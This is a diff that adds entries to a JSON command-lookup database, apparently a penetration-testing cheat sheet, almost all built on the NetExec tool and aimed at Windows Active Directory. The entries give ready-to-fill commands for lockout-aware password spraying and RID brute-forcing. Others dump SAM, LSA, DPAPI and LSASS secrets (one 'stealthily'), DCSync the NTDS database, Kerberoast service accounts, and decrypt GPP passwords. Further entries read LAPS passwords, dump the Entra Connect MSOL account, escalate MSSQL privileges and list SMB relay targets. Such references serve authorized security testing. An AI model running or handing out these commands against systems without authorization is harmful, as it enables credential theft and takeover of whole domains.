@@ -27281,5 +27281,529 @@
       "cat",
       "animation"
     ]
+  },
+  {
+    "title": "nxc",
+    "description": "Check SMB connectivity and print the host's SMB information before trying credentials",
+    "command": "nxc smb {{host}}",
+    "keywords": [
+      "smb",
+      "connectivity",
+      "check",
+      "probe",
+      "information",
+      "host",
+      "netexec",
+      "nxc",
+      "credentials"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "List SMB shares with a NULL session",
+    "command": "nxc smb {{host}} -u '' -p '' --shares",
+    "keywords": [
+      "smb",
+      "shares",
+      "null",
+      "session",
+      "list",
+      "anonymous",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Enumerate domain users over SMB with authenticated credentials",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} --users",
+    "keywords": [
+      "smb",
+      "users",
+      "enumerate",
+      "domain",
+      "authenticated",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Enumerate users over LDAP when SMB user enumeration is blocked",
+    "command": "nxc ldap {{host}} -u {{username}} -p {{password}} --users",
+    "keywords": [
+      "ldap",
+      "users",
+      "enumerate",
+      "domain",
+      "authenticated",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Enumerate domain groups over LDAP with authenticated credentials",
+    "command": "nxc ldap {{host}} -u {{username}} -p {{password}} --groups",
+    "keywords": [
+      "ldap",
+      "groups",
+      "enumerate",
+      "domain",
+      "authenticated",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Read the domain password policy before a spray to find the lockout threshold",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} --pass-pol",
+    "keywords": [
+      "smb",
+      "password",
+      "policy",
+      "pass-pol",
+      "lockout",
+      "threshold",
+      "domain",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "List users currently logged on to the target over SMB",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} --loggedon-users",
+    "keywords": [
+      "smb",
+      "loggedon",
+      "users",
+      "sessions",
+      "list",
+      "target",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Brute-force RIDs up to 10000 to enumerate users and save the result to a log file",
+    "command": "nxc smb {{host}} -u guest -p '' --rid-brute 10000 --log rid-brute.txt",
+    "keywords": [
+      "smb",
+      "rid",
+      "brute",
+      "force",
+      "enumerate",
+      "users",
+      "log",
+      "guest",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Read user descriptions over LDAP for role hints, departments, and passwords left by administrators",
+    "command": "nxc ldap {{host}} -u {{username}} -p {{password}} -M get-desc-users",
+    "keywords": [
+      "ldap",
+      "users",
+      "descriptions",
+      "get-desc-users",
+      "role",
+      "hints",
+      "department",
+      "passwords",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Spider SMB shares with the spider_plus module and list the files it finds",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} -M spider_plus",
+    "keywords": [
+      "smb",
+      "spider",
+      "spider_plus",
+      "shares",
+      "files",
+      "list",
+      "module",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Spider SMB shares and download every discovered file into the current directory",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} -M spider_plus -o DOWNLOAD_FLAG=true OUTPUT_FOLDER=.",
+    "keywords": [
+      "smb",
+      "spider",
+      "spider_plus",
+      "download",
+      "files",
+      "shares",
+      "current",
+      "directory",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Upload a local file to a remote SMB path",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} --put-file {{local_file}} {{remote_file}}",
+    "keywords": [
+      "smb",
+      "put",
+      "put-file",
+      "upload",
+      "file",
+      "remote",
+      "local",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Download a remote SMB file to a local path",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} --get-file {{remote_file}} {{local_file}}",
+    "keywords": [
+      "smb",
+      "get",
+      "get-file",
+      "download",
+      "file",
+      "remote",
+      "local",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Write the hosts that do not require SMB signing to a relay target list",
+    "command": "nxc smb {{host}} --gen-relay-list {{relay_file}}",
+    "keywords": [
+      "smb",
+      "relay",
+      "gen-relay-list",
+      "signing",
+      "hosts",
+      "list",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Spray a user and password list without locking accounts, keep going after a hit, and avoid trying every password against every user",
+    "command": "nxc smb {{host}} -u {{users_file}} -p {{passwords_file}} --continue-on-success --no-bruteforce",
+    "keywords": [
+      "smb",
+      "spray",
+      "password",
+      "users",
+      "list",
+      "continue-on-success",
+      "no-bruteforce",
+      "lockout",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Run an anonymous LDAP query for all directory entries",
+    "command": "nxc ldap {{host}} -u '' -p '' --query \"(objectclass=*)\" \"\"",
+    "keywords": [
+      "ldap",
+      "query",
+      "anonymous",
+      "entries",
+      "search",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Request and save Kerberoastable SPN hashes with an explicit KDC",
+    "command": "nxc ldap {{host}} -u {{username}} -p {{password}} --kerberoasting {{output_file}} --kdcHost {{dc_host}}",
+    "keywords": [
+      "ldap",
+      "kerberoasting",
+      "spn",
+      "hashes",
+      "kdc",
+      "kdcHost",
+      "save",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "GetUserSPNs.py",
+    "description": "Enumerate SPNs for a list of users against an explicit target domain",
+    "command": "GetUserSPNs.py -usersfile {{users_file}} -no-pass -dc-ip {{dc_ip}} -dc-host {{dc_host}} {{domain}} -target-domain {{target_domain}}",
+    "keywords": [
+      "GetUserSPNs.py",
+      "impacket",
+      "kerberoasting",
+      "spn",
+      "users",
+      "target",
+      "domain",
+      "no-pass"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Dump the SAM database, LSA secrets, and DPAPI data in one pass",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} --sam --lsa --dpapi",
+    "keywords": [
+      "smb",
+      "sam",
+      "lsa",
+      "dpapi",
+      "dump",
+      "secrets",
+      "cached",
+      "passwords",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Dump LSASS with the comsvcs stealth method through the lsassy module",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} -M lsassy -o METHOD=comsvcs_stealth",
+    "keywords": [
+      "smb",
+      "lsass",
+      "lsassy",
+      "comsvcs",
+      "stealth",
+      "dump",
+      "module",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "DCSync the NTDS database with domain credentials",
+    "command": "nxc smb {{host}} -d {{domain}} -u {{username}} -p {{password}} --ntds",
+    "keywords": [
+      "smb",
+      "ntds",
+      "dcsync",
+      "domain",
+      "credentials",
+      "extract",
+      "passwords",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Decrypt passwords stored in a Group Policy Preferences Groups.xml file",
+    "command": "nxc smb {{host}} -u '' -p '' -M gpp_password",
+    "keywords": [
+      "smb",
+      "gpp",
+      "gpp_password",
+      "group",
+      "policy",
+      "preferences",
+      "groups.xml",
+      "decrypt",
+      "passwords",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Recover autologin credentials from a Group Policy Preferences Registry.xml file",
+    "command": "nxc smb {{host}} -u '' -p '' -M gpp_autologin",
+    "keywords": [
+      "smb",
+      "gpp",
+      "gpp_autologin",
+      "group",
+      "policy",
+      "preferences",
+      "registry.xml",
+      "autologin",
+      "credentials",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Read LAPS v1 and v2 local administrator passwords over SMB",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} --laps",
+    "keywords": [
+      "smb",
+      "laps",
+      "local",
+      "administrator",
+      "passwords",
+      "read",
+      "v1",
+      "v2",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Dump the MSOL account used by Entra Connect so it can DCSync",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} -M msol",
+    "keywords": [
+      "smb",
+      "msol",
+      "entra",
+      "connect",
+      "account",
+      "dump",
+      "dcsync",
+      "azure",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Check MSSQL authentication on a non-default port with local auth",
+    "command": "nxc mssql {{host}} -u {{username}} -p {{password}} --local-auth --port 1434",
+    "keywords": [
+      "mssql",
+      "authentication",
+      "check",
+      "local-auth",
+      "port",
+      "non-default",
+      "sql",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Run the MSSQL privilege-escalation module",
+    "command": "nxc mssql {{host}} -u {{username}} -p {{password}} -M mssql_priv -o ACTION=privesc",
+    "keywords": [
+      "mssql",
+      "privilege",
+      "escalation",
+      "privesc",
+      "module",
+      "mssql_priv",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Check whether the Print Spooler service is exposed",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} -M spooler",
+    "keywords": [
+      "smb",
+      "spooler",
+      "printer",
+      "service",
+      "check",
+      "printnightmare",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Check whether the WebDAV service is exposed",
+    "command": "nxc smb {{host}} -u {{username}} -p {{password}} -M webdav",
+    "keywords": [
+      "smb",
+      "webdav",
+      "service",
+      "check",
+      "exposed",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Read all ACEs for a target user with the daclread module",
+    "command": "nxc ldap {{dc_host}} -u {{username}} -p {{password}} --kdcHost {{dc_host}} -M daclread -o TARGET={{target_user}} ACTION=read",
+    "keywords": [
+      "ldap",
+      "daclread",
+      "aces",
+      "target",
+      "user",
+      "permissions",
+      "read",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Read the rights a principal has over a target user with daclread",
+    "command": "nxc ldap {{dc_host}} -u {{username}} -p {{password}} --kdcHost {{dc_host}} -M daclread -o TARGET={{target_user}} ACTION=read PRINCIPAL={{principal_user}}",
+    "keywords": [
+      "ldap",
+      "daclread",
+      "rights",
+      "principal",
+      "target",
+      "user",
+      "permissions",
+      "read",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "Find principals with DCSync rights on the domain using daclread",
+    "command": "nxc ldap {{dc_host}} -u {{username}} -p {{password}} --kdcHost {{dc_host}} -M daclread -o TARGET_DN=\"{{base_dn}}\" ACTION=read RIGHTS=DCSync",
+    "keywords": [
+      "ldap",
+      "daclread",
+      "dcsync",
+      "rights",
+      "domain",
+      "principals",
+      "find",
+      "netexec",
+      "nxc"
+    ]
+  },
+  {
+    "title": "nxc",
+    "description": "List domain controllers and enumerate domain trusts",
+    "command": "nxc ldap {{host}} -u {{username}} -p {{password}} --dc-list",
+    "keywords": [
+      "ldap",
+      "dc-list",
+      "domain",
+      "controllers",
+      "trusts",
+      "enumerate",
+      "list",
+      "netexec",
+      "nxc"
+    ]
   }
 ]
